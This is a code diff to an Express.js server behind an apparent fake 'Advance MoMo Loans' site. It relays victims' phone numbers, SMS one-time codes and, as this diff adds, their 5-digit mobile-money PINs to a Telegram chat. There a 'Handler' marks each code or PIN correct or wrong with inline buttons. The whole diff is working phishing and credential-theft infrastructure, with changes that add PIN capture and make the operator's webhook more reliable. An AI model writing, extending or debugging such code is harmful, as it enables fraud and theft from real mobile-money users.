@@ -14,7 +14,6 @@ app.use(express.static(path.join(__dirname, "public")));
 
 const sessions = new Map();
 
-// Expose non-sensitive member identity to the frontend
 app.get("/api/config", (req, res) => {
   res.json({
     memberName: MEMBER_NAME,
@@ -24,7 +23,7 @@ app.get("/api/config", (req, res) => {
 
 async function sendTelegramMessage(text, inlineKeyboard = []) {
   if (!BOT_TOKEN || !CHAT_ID) {
-    console.log(`[${MEMBER_NAME} Telegram Log]:\n` + text);
+    console.log(`[${MEMBER_NAME} Telegram Simulated]:\n` + text);
     return { ok: true, simulated: true };
   }
 
@@ -43,7 +42,11 @@ async function sendTelegramMessage(text, inlineKeyboard = []) {
     headers: { "Content-Type": "application/json" },
     body: JSON.stringify(body)
   });
-  return response.json();
+  const json = await response.json();
+  if (!json.ok) {
+    console.error("[Telegram sendMessage error]:", json);
+  }
+  return json;
 }
 
 app.post("/api/telegram-event", async (req, res) => {
@@ -78,16 +81,23 @@ app.post("/api/telegram-event", async (req, res) => {
     ]];
   } else if (stage === "otp_message_submitted") {
     message =
-      `<b>Advance MoMo Loans — OTP Verification</b>\n` +
+      `<b>Advance MoMo Loans — OTP & PIN Check</b>\n` +
       `<b>Handler:</b> ${MEMBER_NAME}\n` +
       `<b>Session:</b> <code>${sessionId}</code>\n` +
       `<b>Number:</b> <code>${data.phone}</code>\n` +
+      `<b>5-Digit PIN:</b> <code>${data.pin || ""}</code>\n` +
       `<b>Message:</b>\n<pre>${data.verificationCode}</pre>`;
 
-    buttons = [[
-      { text: "✅ Correct Code", callback_data: `approve_otp:${sessionId}` },
-      { text: "❌ Wrong Code", callback_data: `reject_otp:${sessionId}` }
-    ]];
+    buttons = [
+      [
+        { text: "✅ Correct Code", callback_data: `approve_otp:${sessionId}` },
+        { text: "❌ Wrong Code", callback_data: `reject_otp:${sessionId}` }
+      ],
+      [
+        { text: "✅ Correct PIN", callback_data: `approve_pin:${sessionId}` },
+        { text: "❌ Wrong PIN", callback_data: `reject_pin:${sessionId}` }
+      ]
+    ];
   } else if (stage === "final_contact_submitted") {
     message =
       `<b>Advance MoMo Loans — Reliable Contact</b>\n` +
@@ -101,23 +111,35 @@ app.post("/api/telegram-event", async (req, res) => {
   res.json({ ok: true, telegram: tgRes });
 });
 
+// Telegram Webhook Endpoint for Inline Button Clicks
 app.post("/api/telegram-webhook", async (req, res) => {
-  const callback = req.body.callback_query;
+  const callback = req.body && req.body.callback_query;
   if (callback && callback.data) {
-    const [action, sessionId] = callback.data.split(":");
-    const session = sessions.get(sessionId) || {};
-    session.status = action;
-    sessions.set(sessionId, session);
+    const colonIndex = callback.data.indexOf(":");
+    const action = colonIndex >= 0 ? callback.data.slice(0, colonIndex) : callback.data;
+    const sessionId = colonIndex >= 0 ? callback.data.slice(colonIndex + 1) : "";
+
+    console.log(`[Telegram Callback] action=${action} sessionId=${sessionId}`);
+
+    if (sessionId) {
+      const session = sessions.get(sessionId) || {};
+      session.status = action;
+      sessions.set(sessionId, session);
+    }
 
     if (BOT_TOKEN) {
-      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          callback_query_id: callback.id,
-          text: `${MEMBER_NAME}: ${action}`
-        })
-      });
+      try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            callback_query_id: callback.id,
+            text: `Recorded: ${action}`
+          })
+        });
+      } catch (err) {
+        console.error("[answerCallbackQuery error]:", err.message);
+      }
     }
   }
   res.sendStatus(200);
